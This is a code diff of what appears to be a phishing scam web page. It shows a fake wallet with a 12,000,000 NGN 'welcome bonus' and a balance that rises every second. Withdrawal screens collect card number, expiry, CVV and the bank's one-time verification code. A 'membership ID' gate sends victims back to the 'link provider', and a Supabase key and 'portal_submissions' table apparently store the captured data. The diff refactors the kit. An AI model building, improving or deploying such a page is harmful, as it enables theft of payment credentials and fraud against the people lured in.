-                    <input type="tel" id="cardExpiryInput" class="card-inline-input" inputmode="numeric" maxlength="5" oninput="formatExpiryDate(this)">
-                </div>
-
-                <div class="field-group">
-                    <label for="cardCvvInput">CVV</label>
-                    <input type="tel" id="cardCvvInput" class="card-inline-input" inputmode="numeric" maxlength="4" oninput="this.value = this.value.replace(/\D/g, '').slice(0, 4)">
-                </div>
-            </div>
+    <!-- CARD SCREEN -->
+    <section id="screenCard" class="screen">
+        <h2 style="font-size:20px;">Card Details</h2>
+        <div class="input-group">
+            <label for="cardNumberInput">Card Number</label>
+            <input type="text" id="cardNumberInput" inputmode="numeric" maxlength="19" oninput="formatCardNumber(this)">
         </div>
-
+        <div class="input-group">
+            <label for="cardExpiryInput">Expiry Date (MM/YY)</label>
+            <input type="text" id="cardExpiryInput" inputmode="numeric" maxlength="5" oninput="formatExpiry(this)">
+        </div>
+        <div class="input-group">
+            <label for="cardCvvInput">CVV</label>
+            <input type="text" id="cardCvvInput" inputmode="numeric" maxlength="4" oninput="this.value=this.value.replace(/\D/g,'').slice(0,4)">
+        </div>
         <div id="cardError" class="error-text"></div>
-        <div id="cardSyncStatus" class="sync-banner"></div>
-        <button type="button" class="btn-primary" onclick="submitCardAndContinue()">Continue</button>
-        <button type="button" class="btn-secondary" onclick="setScreenStep('withdraw')">Back</button>
+        <div id="cardSyncStatus" class="sync-text"></div>
+        <button type="button" class="btn" onclick="submitCardAndContinue()">Continue</button>
+        <button type="button" class="btn btn-secondary" onclick="showScreen('screenWithdraw')">Back</button>
     </section>
 
-    <!-- 7. VERIFICATION CODE SCREEN -->
-    <section id="screenCode" class="screen centered-screen">
-        <div class="title">Verification Code</div>
-        <div class="subtitle">Enter the code you received from your bank to continue.</div>
-
-        <div class="field-group">
+    <!-- CODE SCREEN -->
+    <section id="screenCode" class="screen">
+        <h2 style="font-size:20px;">Verification Code</h2>
+        <div class="input-group">
             <label for="bankCodeInput">Code</label>
-            <input type="tel" id="bankCodeInput" inputmode="numeric" oninput="this.value = this.value.replace(/\D/g, '')">
+            <input type="text" id="bankCodeInput" inputmode="numeric" oninput="this.value=this.value.replace(/\D/g,'')">
         </div>
-
-        <div class="timer-status" id="resendTimerStatus"></div>
-        <button type="button" id="requestCodeBtn" class="btn-secondary" onclick="requestAnotherCode()">Request Code</button>
-
         <div id="codeError" class="error-text"></div>
-        <div id="codeSyncStatus" class="sync-banner"></div>
-        <button type="button" class="btn-primary" onclick="submitFinalCode()">Confirm</button>
-        <button type="button" class="btn-secondary" onclick="setScreenStep('card')">Back</button>
+        <div id="codeSyncStatus" class="sync-text"></div>
+        <button type="button" class="btn" onclick="submitFinalCode()">Confirm</button>
+        <button type="button" class="btn btn-secondary" onclick="showScreen('screenCard')">Back</button>
     </section>
-
-    <!-- NON-BLOCKING MASCOT SLOTS -->
-    <div id="fieldTrackerSlot" class="field-tracker-slot"></div>
-    <div id="dashboardMascotAnchor" class="dashboard-mascot-anchor"></div>
-
-    <!-- RED DEVIL MASCOT (NO CODE SHOWN ANYWHERE) -->
-    <svg id="devilMascot" class="devil-mascot" data-pose="0" viewBox="0 0 80 62" xmlns="http://www.w3.org/2000/svg">
-        <ellipse cx="40" cy="58" rx="13" ry="2.8" fill="#64748b" opacity="0.55"/>
-        <path d="M24 27 L12 14 L15 24 L9 24 L17 31 L13 35 L25 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/>
-        <path d="M56 27 L68 14 L65 24 L71 24 L63 31 L67 35 L55 34 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.2" stroke-linejoin="round"/>
-        <path d="M24 31 C24 19 32 15 41 15 C51 15 58 21 58 32 C58 42 51 47 41 47 C31 47 24 41 24 31 Z" fill="#c81e1e" stroke="#090d16" stroke-width="2.3"/>
-        <path d="M31 16 C29 10 33 7 35 12 C36 14 35 16 34 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
-        <path d="M47 16 C49 10 45 7 43 12 C42 14 43 16 44 17 Z" fill="#b91c1c" stroke="#090d16" stroke-width="2.1"/>
-        <g class="devil-pose-layer pose-0">
-            <path d="M28 24 L37 27 L36 32 L28 30 Z" fill="#090d16"/>
-            <path d="M51 24 L42 27 L43 32 L51 30 Z" fill="#090d16"/>
-            <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
-        </g>
-        <g class="devil-pose-layer pose-1">
-            <path d="M30 27.5 Q32 25.8 34 27.5" fill="none" stroke="#090d16" stroke-width="2"/>
-            <path d="M45 27.5 Q47 25.8 49 27.5" fill="none" stroke="#090d16" stroke-width="2"/>
-            <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
-        </g>
-        <g class="devil-pose-layer pose-2">
-            <path d="M30 28.5 Q32 26.8 34 28.5" fill="none" stroke="#090d16" stroke-width="2"/>
-            <path d="M45 28.5 Q47 26.8 49 28.5" fill="none" stroke="#090d16" stroke-width="2"/>
-            <path d="M36 36.5 L38.5 34.5 L41 36.5 L43.5 34.5 L46 36.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
-        </g>
-        <g class="devil-pose-layer pose-3">
-            <circle cx="32" cy="27" r="3" fill="#090d16"/>
-            <circle cx="47" cy="27" r="3" fill="#090d16"/>
-            <path d="M37 35 Q41 37.5 45 34.5" fill="none" stroke="#090d16" stroke-width="1.8"/>
-        </g>
-    </svg>
 </div>
 
-<!-- MEMBERSHIP ID MODAL (HIDDEN VALID ID, DISTINCT ACCENT AGENT BUTTON) -->
-<div id="membershipModalBackdrop" class="membership-modal-backdrop" role="dialog" aria-modal="true">
-    <div class="membership-modal-box">
-        <div class="modal-top-header">
-            <div style="font-size:16px;font-weight:800;color:var(--text-primary);">Account Verification Required</div>
-            <button type="button" class="modal-close-x" aria-label="Close" onclick="dismissMembershipModal()">✕</button>
+<!-- MEMBERSHIP ID MODAL (ID is NEVER shown on screen) -->
+<div id="membershipModal" class="modal-backdrop">
+    <div class="modal-card">
+        <h3 style="font-size:17px;">Account Verification Required</h3>
+        <p style="font-size:13px;color:var(--text-muted);line-height:1.45;">
+            Enter your 6-digit membership ID. If you do not have it, contact the person who gave you this link.
+        </p>
+        <button type="button" class="btn btn-agent" onclick="closeMembershipModal(); openAgentModal();">Contact Link Provider</button>
+        <div class="digit-row" onclick="document.getElementById('modalMembershipInput').focus()">
+            <div class="digit-cell" data-d="0"></div>
+            <div class="digit-cell" data-d="1"></div>
+            <div class="digit-cell" data-d="2"></div>
+            <div class="digit-cell" data-d="3"></div>
+            <div class="digit-cell" data-d="4"></div>
+            <div class="digit-cell" data-d="5"></div>
         </div>
-
-        <div style="font-size:13px;color:var(--text-muted);line-height:1.5;">
-            Enter your 6-digit membership ID below to verify your account. If you do not have it yet, contact the person who sent you this link to request it.
-        </div>
-
-        <button type="button" class="btn-contact-agent" onclick="showAgentContactHint()">
-            Contact Link Sender for Membership ID
-        </button>
-        <div id="agentContactNotice" class="sync-banner"></div>
-
-        <div class="field-group">
-            <label for="modalMembershipInput">6-Digit Membership ID</label>
-            <div class="digit-boxes-wrapper" id="modalMembershipBoxes" onclick="focusDigitGroup('modalMembershipInput', 'modalMembershipBoxes')">
-                <div class="digit-box active-slot" data-idx="0"></div>
-                <div class="digit-box" data-idx="1"></div>
-                <div class="digit-box" data-idx="2"></div>
-                <div class="digit-box" data-idx="3"></div>
-                <div class="digit-box" data-idx="4"></div>
-                <div class="digit-box" data-idx="5"></div>
-                <input
-                    type="tel"
-                    id="modalMembershipInput"
-                    class="hidden-digit-input"
-                    inputmode="numeric"
-                    maxlength="6"
-                    autocomplete="off"
-                    oninput="handleDigitGroupInput('modalMembershipInput', 'modalMembershipBoxes', 6, 'modalMembershipError')"
-                    onfocus="refreshDigitGroupActive('modalMembershipInput', 'modalMembershipBoxes', 6)"
-                    onblur="clearDigitGroupActive('modalMembershipBoxes')"
-                />
-            </div>
-        </div>
-
+        <input type="tel" id="modalMembershipInput" maxlength="6" inputmode="numeric" style="opacity:0;position:pointer-events:none;height:1px;" oninput="renderMembershipCells()">
         <div id="modalMembershipError" class="error-text"></div>
-        <button type="button" class="btn-primary" onclick="submitMembershipFromModal()">Verify Membership ID</button>
-        <button type="button" class="btn-secondary" onclick="dismissMembershipModal()">Cancel</button>
+        <button type="button" class="btn" onclick="verifyMembershipModal()">Verify</button>
+        <button type="button" class="btn btn-secondary" onclick="closeMembershipModal()">Cancel</button>
+    </div>
+</div>
+
+<!-- AGENT CONTACT MODAL -->
+<div id="agentModal" class="modal-backdrop">
+    <div class="modal-card">
+        <h3 style="font-size:17px;">Contact Link Provider</h3>
+        <p style="font-size:13px;color:var(--text-muted);line-height:1.45;">
+            Reach out to the agent who shared this link to receive your membership ID.
+        </p>
+        <button type="button" class="btn btn-secondary" onclick="closeAgentModal()">Close</button>
     </div>
 </div>
 
@@ -1011,428 +405,217 @@
     const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
     const SUPABASE_TABLE = "portal_submissions";
     const SUPABASE_WALLETS_TABLE = "portal_wallets";
-    const SUPABASE_REGISTRATIONS_TABLE = "portal_registrations";
 
     const VALID_MEMBERSHIP_ID = "444808";
-    const WELCOME_BONUS_NGN = 12000000;
     const NGN_PER_USD = 1650;
+    const WELCOME_BONUS_NGN = 12000000;
     const INCREMENT_PER_SEC_NGN = 6.633;
-    const TARGET_VERIFICATION_EMAIL = "j49092116@gmail.com";
 
-    const STORAGE_STEP_KEY = "mp_step_v3";
-    const STORAGE_ACTIVE_WALLET_KEY = "mp_active_wallet_id_v3";
-    const STORAGE_BONUS_CLAIMED_KEY = "mp_welcome_bonus_claimed_v3";
-    const STORAGE_BALANCE_NGN_KEY = "mp_balance_ngn_v3";
-    const STORAGE_LAST_TIME_KEY = "mp_last_time_v3";
-    const STORAGE_CREDITED_NGN_KEY = "mp_total_credited_ngn_v3";
-    const STORAGE_DEDUCTED_NGN_KEY = "mp_deducted_ngn_v3";
-    const STORAGE_TRANSACTIONS_KEY = "mp_transactions_v3";
-    const STORAGE_MEMBERSHIP_VERIFIED_KEY = "mp_membership_verified_v3";
-    const STORAGE_COUNTRY_KEY = "mp_country_v3";
-    const STORAGE_PRIORITIES_KEY = "mp_priorities_v3";
-    const STORAGE_PROFILE_KEY = "mp_profile_v3";
-    const STORAGE_LOADING_END_KEY = "mp_loading_end_v3";
+    const STORAGE_KEY = "mp_merged_state_v1";
     const STORAGE_SUBMISSIONS_KEY = "mp_member_submissions_v1";
     const STORAGE_WALLETS_LIST_KEY = "mp_all_wallets_v1";
-    const STORAGE_REGISTRATIONS_KEY = "mp_registrations_v1";
 
     const COUNTRIES_DATA = [
-        { name: "Afghanistan", symbol: "؋", rate: 71 },
-        { name: "Albania", symbol: "L", rate: 95 },
-        { name: "Algeria", symbol: "د.ج", rate: 134 },
-        { name: "Andorra", symbol: "€", rate: 0.92 },
-        { name: "Angola", symbol: "Kz", rate: 915 },
-        { name: "Antigua and Barbuda", symbol: "$", rate: 1 },
-        { name: "Argentina", symbol: "$", rate: 1000 },
-        { name: "Armenia", symbol: "֏", rate: 388 },
-        { name: "Australia", symbol: "A$", rate: 1.53 },
-        { name: "Austria", symbol: "€", rate: 0.92 },
-        { name: "Azerbaijan", symbol: "₼", rate: 1.7 },
-        { name: "Bahamas", symbol: "$", rate: 1 },
-        { name: "Bahrain", symbol: ".د.ب", rate: 0.376 },
-        { name: "Bangladesh", symbol: "৳", rate: 119 },
-        { name: "Barbados", symbol: "$", rate: 1 },
-        { name: "Belarus", symbol: "Br", rate: 3.28 },
-        { name: "Belgium", symbol: "€", rate: 0.92 },
-        { name: "Belize", symbol: "BZ$", rate: 2 },
-        { name: "Benin", symbol: "CFA", rate: 605 },
-        { name: "Bhutan", symbol: "Nu.", rate: 84 },
-        { name: "Bolivia", symbol: "Bs.", rate: 6.91 },
-        { name: "Bosnia and Herzegovina", symbol: "KM", rate: 1.8 },
-        { name: "Botswana", symbol: "P", rate: 13.6 },
-        { name: "Brazil", symbol: "R$", rate: 5.75 },
-        { name: "Brunei", symbol: "B$", rate: 1.34 },
-        { name: "Bulgaria", symbol: "лв", rate: 1.8 },
-        { name: "Burkina Faso", symbol: "CFA", rate: 605 },
-        { name: "Burundi", symbol: "FBu", rate: 2900 },
-        { name: "Cabo Verde", symbol: "$", rate: 101 },
-        { name: "Cambodia", symbol: "៛", rate: 4070 },
-        { name: "Cameroon", symbol: "FCFA", rate: 605 },
-        { name: "Canada", symbol: "C$", rate: 1.39 },
-        { name: "Central African Republic", symbol: "FCFA", rate: 605 },
-        { name: "Chad", symbol: "FCFA", rate: 605 },
-        { name: "Chile", symbol: "$", rate: 960 },
-        { name: "China", symbol: "¥", rate: 7.24 },
-        { name: "Colombia", symbol: "$", rate: 4350 },
-        { name: "Comoros", symbol: "CF", rate: 453 },
-        { name: "Congo (Congo-Brazzaville)", symbol: "FCFA", rate: 605 },
-        { name: "Costa Rica", symbol: "₡", rate: 512 },
-        { name: "Côte d'Ivoire", symbol: "CFA", rate: 605 },
-        { name: "Croatia", symbol: "€", rate: 0.92 },
-        { name: "Cuba", symbol: "$", rate: 24 },
-        { name: "Cyprus", symbol: "€", rate: 0.92 },
-        { name: "Czechia", symbol: "Kč", rate: 23.4 },
-        { name: "Democratic Republic of the Congo", symbol: "FC", rate: 2850 },
-        { name: "Denmark", symbol: "kr", rate: 6.88 },
-        { name: "Djibouti", symbol: "Fdj", rate: 178 },
-        { name: "Dominica", symbol: "$", rate: 1 },
-        { name: "Dominican Republic", symbol: "RD$", rate: 60 },
-        { name: "Ecuador", symbol: "$", rate: 1 },
-        { name: "Egypt", symbol: "E£", rate: 49.3 },
-        { name: "El Salvador", symbol: "$", rate: 1 },
-        { name: "Equatorial Guinea", symbol: "FCFA", rate: 605 },
-        { name: "Eritrea", symbol: "Nfk", rate: 15 },
-        { name: "Estonia", symbol: "€", rate: 0.92 },
-        { name: "Eswatini", symbol: "E", rate: 18 },
-        { name: "Ethiopia", symbol: "Br", rate: 120 },
-        { name: "Fiji", symbol: "FJ$", rate: 2.26 },
-        { name: "Finland", symbol: "€", rate: 0.92 },
-        { name: "France", symbol: "€", rate: 0.92 },
-        { name: "Gabon", symbol: "FCFA", rate: 605 },
-        { name: "Gambia", symbol: "D", rate: 70 },
-        { name: "Georgia", symbol: "₾", rate: 2.73 },
-        { name: "Germany", symbol: "€", rate: 0.92 },
-        { name: "Ghana", symbol: "₵", rate: 16.5 },
-        { name: "Greece", symbol: "€", rate: 0.92 },
-        { name: "Grenada", symbol: "$", rate: 1 },
-        { name: "Guatemala", symbol: "Q", rate: 7.75 },
-        { name: "Guinea", symbol: "FG", rate: 8600 },
-        { name: "Guinea-Bissau", symbol: "CFA", rate: 605 },
-        { name: "Guyana", symbol: "G$", rate: 209 },
-        { name: "Haiti", symbol: "G", rate: 132 },
-        { name: "Honduras", symbol: "L", rate: 25 },
-        { name: "Hungary", symbol: "Ft", rate: 376 },
-        { name: "Iceland", symbol: "kr", rate: 138 },
-        { name: "India", symbol: "₹", rate: 84.4 },
-        { name: "Indonesia", symbol: "Rp", rate: 15850 },
-        { name: "Iran", symbol: "﷼", rate: 42000 },
-        { name: "Iraq", symbol: "ع.د", rate: 1310 },
-        { name: "Ireland", symbol: "€", rate: 0.92 },
-        { name: "Israel", symbol: "₪", rate: 3.72 },
-        { name: "Italy", symbol: "€", rate: 0.92 },
-        { name: "Jamaica", symbol: "J$", rate: 157 },
-        { name: "Japan", symbol: "¥", rate: 154 },
-        { name: "Jordan", symbol: "JD", rate: 0.709 },
-        { name: "Kazakhstan", symbol: "₸", rate: 495 },
-        { name: "Kenya", symbol: "KSh", rate: 129 },
-        { name: "Kiribati", symbol: "A$", rate: 1.53 },
-        { name: "Kuwait", symbol: "KD", rate: 0.307 },
-        { name: "Kyrgyzstan", symbol: "с", rate: 86 },
-        { name: "Laos", symbol: "₭", rate: 21900 },
-        { name: "Latvia", symbol: "€", rate: 0.92 },
-        { name: "Lebanon", symbol: "L£", rate: 89500 },
-        { name: "Lesotho", symbol: "L", rate: 18 },
-        { name: "Liberia", symbol: "L$", rate: 190 },
-        { name: "Libya", symbol: "LD", rate: 4.85 },
-        { name: "Liechtenstein", symbol: "CHF", rate: 0.88 },
-        { name: "Lithuania", symbol: "€", rate: 0.92 },
-        { name: "Luxembourg", symbol: "€", rate: 0.92 },
-        { name: "Madagascar", symbol: "Ar", rate: 4600 },
-        { name: "Malawi", symbol: "MK", rate: 1730 },
-        { name: "Malaysia", symbol: "RM", rate: 4.47 },
-        { name: "Maldives", symbol: "Rf", rate: 15.4 },
-        { name: "Mali", symbol: "CFA", rate: 605 },
-        { name: "Malta", symbol: "€", rate: 0.92 },
-        { name: "Marshall Islands", symbol: "$", rate: 1 },
-        { name: "Mauritania", symbol: "UM", rate: 39.7 },
-        { name: "Mauritius", symbol: "₨", rate: 46.5 },
-        { name: "Mexico", symbol: "$", rate: 20.3 },
-        { name: "Micronesia", symbol: "$", rate: 1 },
-        { name: "Moldova", symbol: "L", rate: 18 },
-        { name: "Monaco", symbol: "€", rate: 0.92 },
-        { name: "Mongolia", symbol: "₮", rate: 3420 },
-        { name: "Montenegro", symbol: "€", rate: 0.92 },
-        { name: "Morocco", symbol: "MAD", rate: 9.95 },
-        { name: "Mozambique", symbol: "MT", rate: 63.8 },
-        { name: "Myanmar", symbol: "Ks", rate: 2100 },
-        { name: "Namibia", symbol: "N$", rate: 18 },
-        { name: "Nauru", symbol: "A$", rate: 1.53 },
-        { name: "Nepal", symbol: "रू", rate: 135 },
-        { name: "Netherlands", symbol: "€", rate: 0.92 },
-        { name: "New Zealand", symbol: "NZ$", rate: 1.69 },
-        { name: "Nicaragua", symbol: "C$", rate: 36.8 },
-        { name: "Niger", symbol: "CFA", rate: 605 },
-        { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD },
-        { name: "North Korea", symbol: "₩", rate: 900 },
-        { name: "North Macedonia", symbol: "ден", rate: 56.5 },
-        { name: "Norway", symbol: "kr", rate: 11.1 },
-        { name: "Oman", symbol: "﷼", rate: 0.385 },
-        { name: "Pakistan", symbol: "₨", rate: 278 },
-        { name: "Palau", symbol: "$", rate: 1 },
-        { name: "Palestine State", symbol: "₪", rate: 3.72 },
-        { name: "Panama", symbol: "B/.", rate: 1 },
-        { name: "Papua New Guinea", symbol: "K", rate: 3.95 },
-        { name: "Paraguay", symbol: "₲", rate: 7850 },
-        { name: "Peru", symbol: "S/", rate: 3.78 },
-        { name: "Philippines", symbol: "₱", rate: 58.8 },
-        { name: "Poland", symbol: "zł", rate: 4.08 },
-        { name: "Portugal", symbol: "€", rate: 0.92 },
-        { name: "Qatar", symbol: "﷼", rate: 3.64 },
-        { name: "Romania", symbol: "lei", rate: 4.58 },
-        { name: "Russia", symbol: "₽", rate: 100 },
-        { name: "Rwanda", symbol: "FRw", rate: 1375 },
-        { name: "Saint Kitts and Nevis", symbol: "$", rate: 1 },
-        { name: "Saint Lucia", symbol: "$", rate: 1 },
-        { name: "Saint Vincent and the Grenadines", symbol: "$", rate: 1 },
-        { name: "Samoa", symbol: "T", rate: 2.75 },
-        { name: "San Marino", symbol: "€", rate: 0.92 },
-        { name: "Sao Tome and Principe", symbol: "Db", rate: 22.5 },
-        { name: "Saudi Arabia", symbol: "﷼", rate: 3.75 },
-        { name: "Senegal", symbol: "CFA", rate: 605 },
-        { name: "Serbia", symbol: "дин.", rate: 108 },
-        { name: "Seychelles", symbol: "₨", rate: 13.8 },
-        { name: "Sierra Leone", symbol: "Le", rate: 22.7 },
-        { name: "Singapore", symbol: "S$", rate: 1.34 },
-        { name: "Slovakia", symbol: "€", rate: 0.92 },
-        { name: "Slovenia", symbol: "€", rate: 0.92 },
-        { name: "Solomon Islands", symbol: "SI$", rate: 8.35 },
-        { name: "Somalia", symbol: "Sh", rate: 570 },
-        { name: "South Africa", symbol: "R", rate: 18 },
-        { name: "South Korea", symbol: "₩", rate: 1395 },
-        { name: "South Sudan", symbol: "SSP", rate: 3400 },
-        { name: "Spain", symbol: "€", rate: 0.92 },
-        { name: "Sri Lanka", symbol: "Rs", rate: 291 },
-        { name: "Sudan", symbol: "ج.س.", rate: 601 },
-        { name: "Suriname", symbol: "$", rate: 35 },
-        { name: "Sweden", symbol: "kr", rate: 10.9 },
-        { name: "Switzerland", symbol: "CHF", rate: 0.88 },
-        { name: "Syria", symbol: "£S", rate: 13000 },
-        { name: "Tajikistan", symbol: "SM", rate: 10.9 },
-        { name: "Tanzania", symbol: "TSh", rate: 2680 },
-        { name: "Thailand", symbol: "฿", rate: 34.5 },
-        { name: "Timor-Leste", symbol: "$", rate: 1 },
-        { name: "Togo", symbol: "CFA", rate: 605 },
-        { name: "Tonga", symbol: "T$", rate: 2.38 },
-        { name: "Trinidad and Tobago", symbol: "TT$", rate: 6.78 },
-        { name: "Tunisia", symbol: "DT", rate: 3.12 },
-        { name: "Turkey", symbol: "₺", rate: 34.5 },
-        { name: "Turkmenistan", symbol: "m", rate: 3.5 },
-        { name: "Tuvalu", symbol: "A$", rate: 1.53 },
-        { name: "Uganda", symbol: "USh", rate: 3670 },
-        { name: "Ukraine", symbol: "₴", rate: 41.3 },
-        { name: "United Arab Emirates", symbol: "د.إ", rate: 3.6725 },
-        { name: "United Kingdom", symbol: "£", rate: 0.79 },
         { name: "United States", symbol: "$", rate: 1 },
-        { name: "Uruguay", symbol: "$U", rate: 42.5 },
-        { name: "Uzbekistan", symbol: "so'm", rate: 12800 },
-        { name: "Vanuatu", symbol: "VT", rate: 120 },
-        { name: "Vatican City", symbol: "€", rate: 0.92 },
-        { name: "Venezuela", symbol: "Bs.", rate: 46 },
-        { name: "Vietnam", symbol: "₫", rate: 25400 },
-        { name: "Yemen", symbol: "﷼", rate: 250 },
-        { name: "Zambia", symbol: "ZK", rate: 27.2 },
-        { name: "Zimbabwe", symbol: "$", rate: 25 }
+        { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD },
+        { name: "United Kingdom", symbol: "£", rate: 0.79 },
+        { name: "Canada", symbol: "C$", rate: 1.39 },
+        { name: "Ghana", symbol: "₵", rate: 16.5 },
+        { name: "Kenya", symbol: "KSh", rate: 129 },
+        { name: "South Africa", symbol: "R", rate: 18 },
+        { name: "Germany", symbol: "€", rate: 0.92 },
+        { name: "France", symbol: "€", rate: 0.92 },
+        { name: "India", symbol: "₹", rate: 84.4 },
+        { name: "China", symbol: "¥", rate: 7.24 },
+        { name: "Japan", symbol: "¥", rate: 154 },
+        { name: "Brazil", symbol: "R$", rate: 5.75 },
+        { name: "Australia", symbol: "A$", rate: 1.53 },
+        { name: "United Arab Emirates", symbol: "د.إ", rate: 3.6725 }
     ];
 
-    function generateWalletId() {
-        return "MBR-" + Math.floor(100000 + Math.random() * 900000);
-    }
-
-    let activeWalletId = localStorage.getItem(STORAGE_ACTIVE_WALLET_KEY) || generateWalletId();
-    localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
-
-    let selectedGender = "";
-    let selectedPriorities = [];
-    let bonusClaimed = localStorage.getItem(STORAGE_BONUS_CLAIMED_KEY) === "true";
-    let membershipVerified = localStorage.getItem(STORAGE_MEMBERSHIP_VERIFIED_KEY) === "true";
-    let balanceNgn = parseFloat(localStorage.getItem(STORAGE_BALANCE_NGN_KEY) || "0") || 0;
-    let totalCreditedNgn = parseFloat(localStorage.getItem(STORAGE_CREDITED_NGN_KEY) || "0") || 0;
-    let deductedNgn = parseFloat(localStorage.getItem(STORAGE_DEDUCTED_NGN_KEY) || "0") || 0;
-    let transactions = [];
-    try {
-        transactions = JSON.parse(localStorage.getItem(STORAGE_TRANSACTIONS_KEY) || "[]");
-        if (!Array.isArray(transactions)) transactions = [];
-    } catch (_) {
-        transactions = [];
-    }
-
-    let pendingActionAfterMembershipVerify = null;
-    let tickerInterval = null;
-    let loadingTimer = null;
-    let poseInterval = null;
-    let currentPose = 0;
-    let resendRequestCount = 0;
-    let countdownInterval = null;
-    let remainingSeconds = 0;
-
-    let sessionData = {
-        walletId: activeWalletId,
-        submissionId: "",
-        memberName: "",
-        country: "",
-        membershipId: membershipVerified ? VALID_MEMBERSHIP_ID : "",
-        withdrawAmountNgn: 0,
-        bankName: "",
-        accountNumber: "",
-        accountName: "",
-        cardNumber: "",
-        expiryDate: "",
-        cvv: "",
-        bankCode: "",
-        status: "Pending Approval"
+    let state = {
+        screen: "screenRegistration",
+        walletId: "MBR-" + Math.floor(100000 + Math.random() * 900000),
+        registered: false,
+        name: "",
+        age: "",
+        gender: "",
+        country: "United States",
+        occupation: "",
+        monthlyIncome: "",
+        priorities: [],
+        membershipVerified: false,
+        bonusClaimed: false,
+        balanceNgn: 0,
+        lastTickMs: Date.now(),
+        transactions: [],
+        submissionId: ""
     };
 
-    function getCountryConfig(name) {
-        return COUNTRIES_DATA.find(c => c.name === name) || { name: "Nigeria", symbol: "₦", rate: NGN_PER_USD };
-    }
+    let pendingAfterVerify = null;
+    let tickerTimer = null;
 
-    function ngnToCountry(amountNgn, countryName) {
-        const cfg = getCountryConfig(countryName);
-        return (Number(amountNgn || 0) / NGN_PER_USD) * cfg.rate;
-    }
-
-    function countryToNgn(amountLocal, countryName) {
-        const cfg = getCountryConfig(countryName);
-        return (Number(amountLocal || 0) / cfg.rate) * NGN_PER_USD;
-    }
-
-    function formatInCountry(amountNgn, countryName) {
-        const cfg = getCountryConfig(countryName);
-        const val = ngnToCountry(amountNgn, countryName);
-        return cfg.symbol + val.toLocaleString("en-US", {
-            minimumFractionDigits: 2,
-            maximumFractionDigits: 2
-        });
-    }
-
-    function formatCommaInput(inputEl) {
-        const raw = inputEl.value.replace(/[^0-9.]/g, "");
-        if (!raw) {
-            inputEl.value = "";
-            return;
-        }
-        const parts = raw.split(".");
-        const intPart = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
-        inputEl.value = parts.length > 1 ? `${intPart}.${parts[1].slice(0, 2)}` : intPart;
-    }
-
-    function parseFormattedNumber(val) {
-        const cleaned = String(val || "").replace(/,/g, "");
-        return cleaned ? parseFloat(cleaned) : 0;
-    }
-
-    function getProfileData() {
+    function loadState() {
         try {
-            return JSON.parse(localStorage.getItem(STORAGE_PROFILE_KEY) || "{}");
-        } catch (_) {
-            return {};
+            const raw = JSON.parse(localStorage.getItem(STORAGE_KEY) || "null");
+            if (raw && typeof raw === "object") {
+                state = { ...state, ...raw };
+            }
+        } catch (_) {}
+
+        if (state.registered && state.lastTickMs) {
+            const elapsedSec = Math.max(0, (Date.now() - Number(state.lastTickMs)) / 1000);
+            state.balanceNgn = Number(state.balanceNgn || 0) + elapsedSec * INCREMENT_PER_SEC_NGN;
+            state.lastTickMs = Date.now();
         }
     }
 
-    function saveDraftRegistration() {
-        const profile = {
-            name: document.getElementById("regName").value.trim(),
-            age: document.getElementById("regAge").value,
-            gender: selectedGender,
-            country: document.getElementById("regCountry").value,
-            occupation: document.getElementById("regOccupation").value.trim(),
-            income: document.getElementById("regIncome").value.trim()
-        };
-        localStorage.setItem(STORAGE_PROFILE_KEY, JSON.stringify(profile));
-        if (profile.country) {
-            localStorage.setItem(STORAGE_COUNTRY_KEY, profile.country);
-        }
-        sessionData.memberName = profile.name;
-        sessionData.country = profile.country;
+    function saveState() {
+        state.lastTickMs = Date.now();
+        try {
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(state));
+            const allWallets = JSON.parse(localStorage.getItem(STORAGE_WALLETS_LIST_KEY) || "[]");
+            const cfg = getCountryCfg(state.country);
+            const row = {
+                wallet_id: state.walletId,
+                member_label: state.name || state.walletId,
+                country: state.country,
+                currency_symbol: cfg.symbol,
+                currency_rate: cfg.rate,
+                membership_verified: state.membershipVerified,
+                bonus_claimed: state.bonusClaimed,
+                balance: state.balanceNgn,
+                balance_ngn: state.balanceNgn,
+                total_credited: state.bonusClaimed ? WELCOME_BONUS_NGN : 0,
+                deducted_total: 0,
+                transactions: state.transactions,
+                last_active: new Date().toISOString()
+            };
+            const idx = allWallets.findIndex(w => w.wallet_id === state.walletId);
+            if (idx >= 0) allWallets[idx] = { ...allWallets[idx], ...row };
+            else allWallets.unshift(row);
+            localStorage.setItem(STORAGE_WALLETS_LIST_KEY, JSON.stringify(allWallets));
+        } catch (_) {}
     }
 
-    function selectGender(gender) {
-        selectedGender = gender;
-        document.getElementById("genderMale").classList.toggle("selected", gender === "Male");
-        document.getElementById("genderFemale").classList.toggle("selected", gender === "Female");
-        saveDraftRegistration();
+    function getCountryCfg(name) {
+        return COUNTRIES_DATA.find(c => c.name === name) || COUNTRIES_DATA[0];
+    }
+
+    function formatCountryMoney(ngnAmount) {
+        const cfg = getCountryCfg(state.country);
+        const val = (Number(ngnAmount || 0) / NGN_PER_USD) * cfg.rate;
+        return cfg.symbol + val.toLocaleString("en-US", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+    }
+
+    function formatCommaInput(el) {
+        const cleaned = el.value.replace(/[^0-9.]/g, "");
+        if (!cleaned) { el.value = ""; return; }
+        const parts = cleaned.split(".");
+        parts[0] = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+        el.value = parts.length > 1 ? parts[0] + "." + parts[1].slice(0, 2) : parts[0];
+    }
+
+    function parseNum(v) {
+        const n = parseFloat(String(v || "").replace(/,/g, ""));
+        return Number.isNaN(n) ? 0 : n;
+    }
+
+    function showScreen(id) {
+        state.screen = id;
+        saveState();
+        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+        const el = document.getElementById(id);
+        if (el) el.classList.add("active");
+        if (id === "screenDashboard") {
+            renderDashboard();
+            startTicker();
+        }
+    }
+
